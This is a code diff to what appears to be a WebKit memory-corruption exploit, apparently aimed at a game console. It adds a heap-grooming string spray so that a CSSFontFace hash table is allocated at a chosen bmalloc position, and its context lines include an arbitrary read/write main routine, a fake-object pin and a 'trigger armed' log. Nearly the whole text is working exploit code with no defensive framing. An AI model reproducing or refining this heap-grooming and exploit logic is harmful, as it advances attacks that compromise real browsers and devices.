@@ -1,10 +1,14 @@
 //#region Constants
-const FACE_CARRIER_COUNT = 2000;
+const FACE_CARRIER_COUNT = 256;
 // Runtime geometry variant: default is the tuned 1700-pair lottery chain.
 // Set window.PAIR_VARIANT='small' for the 1200-pair memory experiment.
 const VARIANT_SMALL = typeof globalThis !== 'undefined' && globalThis.PAIR_VARIANT === 'small';
 const STREAM_PAIR_COUNT = VARIANT_SMALL ? 1200 : 1700;
 const STRING_CHAR_COUNT = 60;
+// probe750: pre-load 0x50-class groom so the CSSFontFace m_clients table lands in a fresh
+// bmalloc chunk INTERIOR, not the last page (which trips CAL_TARGET_CHUNK_BOUNDARY on our console).
+const CAL_GROOM_COUNT = (typeof globalThis !== 'undefined' && globalThis.CAL_GROOM_COUNT) || 2048;
+const cal_groom = [];
 const HASH_TABLE_OFFSET = 28;
 const HASH_TABLE_SIZE = 0x00400000;
 
@@ -2317,6 +2321,12 @@ function pin_fake_object() {
 
 async function arw_main() {
   if (!check_environment()) return userland_done;
+  // probe750: bias the 0x50 free list so probe_face's m_clients table draws from a chunk interior.
+  for (let g = 0; g < CAL_GROOM_COUNT; g++) {
+    const f = new Array(STRING_CHAR_COUNT);
+    for (let c = 0; c < STRING_CHAR_COUNT; c++) f[c] = 0x41 + (c & 15);
+    cal_groom.push(String.fromCharCode.apply(null, f));
+  }
   if (!init_fontface()) return userland_done;
 
   logger.info('trigger armed');
